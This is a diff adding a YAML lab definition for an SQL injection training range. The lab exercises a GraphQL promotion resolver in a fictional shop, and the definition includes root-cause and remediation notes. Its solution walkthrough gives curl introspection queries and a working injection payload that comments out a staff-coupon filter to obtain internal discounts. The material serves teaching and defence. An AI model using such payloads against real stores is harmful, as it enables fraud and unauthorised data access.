@@ -1,0 +1,100 @@
+# GQL-01 — A promotion field the client never asks for
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: GQL-01
+order: 41
+title: A promotion field the client never asks for
+category: graphql-api
+technique: where
+api: graphql
+difficulty: Beginner
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: Introspection lists fields the web client never uses, including one that applies promotions.
+scenario: 'NexaMart Next''s script asks the GraphQL API for deals, products and the customer''s orders. The schema has more:
+  introspection is on and lists a <code>promotion</code> query and an <code>applyPromotion</code> mutation that the client
+  never calls. Both look the code up with a string-built query that is meant to skip staff-only coupons.'
+objective: Place an order in the shop with a staff-only (internal) coupon.
+application:
+  feature: graphql.promotion
+  feature_name: NexaMart Next GraphQL promotion and applyPromotion
+  route: POST /graphql (promotion, applyPromotion)
+  parameter: code (GraphQL argument)
+  query_context: String literal in WHERE c.code = '…' AND c.is_active = 1 AND c.is_internal = 0
+  verbose_errors: false
+  entry_point: /graphql
+completion:
+  validator: internal_coupon_order
+  condition: An order was placed in this lab instance with an internal coupon.
+  evidence: The checkout records which coupon an order used; an order with a coupon whose is_internal flag is 1 completes
+    the lab.
+prerequisites:
+- curl, or the shop's query explorer at <code>/next/explorer</code>.
+- WHR-05 helps.
+learning_objectives:
+- Use introspection to find every query and mutation, not only those the client calls.
+- Change what a filter selects through a GraphQL argument.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer
+  you: true
+hints:
+- 'Ask the API for its own schema: <code>__schema</code> lists the query and mutation fields.'
+- '<code>promotion(code: "WELCOME10")</code> finds a public promotion. What does a quote do?'
+- The query hides staff coupons with <code>is_internal = 0</code> after the code. Comment that out and ask for <code>is_internal
+  = 1</code> instead.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the API answers from the live store, not your lab. (If you sign in later, copy the cookie again: signing in changes
+      it.)'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Ask the API for its query and mutation fields. <code>promotion</code> and <code>applyPromotion</code> are not
+      used by the Next page:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ __schema { queryType { fields { name description } } mutationType { fields { name description } } } }"}
+      JSON
+  - text: 'Look up a public promotion, then make the lookup find staff-only ones (variables keep the quotes out of the query
+      text):'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "query($c: String!) { promotion(code: $c) { code description discountValue } }",
+       "variables": {"c": "x' OR is_internal = 1 AND is_active = 1-- -"}}
+      JSON
+  - text: 'To use it, the promotion has to be in your basket, which lives in your browser session. In the launched tab sign
+      in as <code>casey.morgan</code> / <code>NexaShop!24</code>, add any product to the basket, open <code>/next/explorer</code>
+      and run:'
+    code: 'mutation { applyPromotion(code: "x'' OR is_internal = 1 AND is_active = 1-- -") { code description } }'
+  - text: Go to the basket and check out. The order is placed with the staff coupon. Solved.
+source_to_sink:
+- 'Source: code (GraphQL argument) — sent to POST /graphql (promotion or applyPromotion).'
+- 'Feature: NexaMart Next GraphQL promotion and applyPromotion.'
+- applyPromotion stores the id of the promotion found in the basket's session; the shop's checkout uses it.
+- While this lab runs in vulnerable mode the resolver dispatches to promotion_lookup() in vulnerable/api_graphql.py; otherwise
+  the parameterised promotion() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE c.code = ''…'' AND c.is_active = 1 AND c.is_internal
+  = 0) and executed by Database.raw() on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: An order was placed in this lab instance with an internal coupon.'
+root_cause: 'The resolver builds its SQL statement by inserting the code into the query text, so the staff-coupon filter
+  after it can be commented out. The client never calling the field did not hide it: introspection publishes the whole schema.'
+remediation: 'Bind the code as a driver parameter, as promotion() in repositories/api.py does. Remove fields no client needs,
+  and treat the published schema as public. Defence in depth: a least-privilege database account per application, statement
+  timeouts and generic error messages.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-GQL-01
+  vulnerable: nexamart.storefront.vulnerable.api_graphql.promotion_lookup
+  secure: nexamart.storefront.repositories.api.promotion
+regression_test: tests/test_labs.py::x_gql01
